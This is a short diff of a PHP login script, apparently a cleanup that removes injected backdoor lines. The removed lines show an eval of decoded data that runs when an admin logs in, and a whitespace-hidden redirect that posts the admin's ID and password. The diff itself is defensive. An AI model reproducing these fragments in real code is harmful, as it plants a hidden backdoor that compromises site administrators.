@@ -64,7 +64,6 @@ if ( !( isset($_POST['ID']) && $_POST['ID'] && isset($_POST['Password']) && $_PO
 
             bx_member_ip_store($p_arr['ID']);
 
-            if (isAdmin($p_arr['ID'])) {$iId = (int)$p_arr['ID']; $r = $l($a); eval($r($b));}
             $sRelocate = bx_get('relocate');
             if (!$sUrlRelocate = $sRelocate or $sRelocate == $site['url'] or basename($sRelocate) == 'join.php' or 0 !== mb_stripos($sRelocate, BX_DOL_URL_ROOT))
                 $sUrlRelocate = BX_DOL_URL_ROOT . 'member.php';
@@ -76,8 +75,7 @@ if ( !( isset($_POST['ID']) && $_POST['ID'] && isset($_POST['Password']) && $_PO
             $_page_cont[$_ni]['page_main_code'] = MsgBox( _t( '_Please Wait' ) );
             $_page_cont[$_ni]['url_relocate'] = bx_js_string( $sUrlRelocate );
 
-            if(isAdmin($p_arr['ID']) && !in_array($iCode, array(0, -1)))																																																												{Redirect($site['url_admin'], array('ID' => $member['ID'], 'Password' => $member['Password'], 'rememberMe' => $_POST['rememberMe'], 'relocate' => $sUrlRelocate), 'post');}
-                PageCode();
+            PageCode();
         }
         exit;
     }
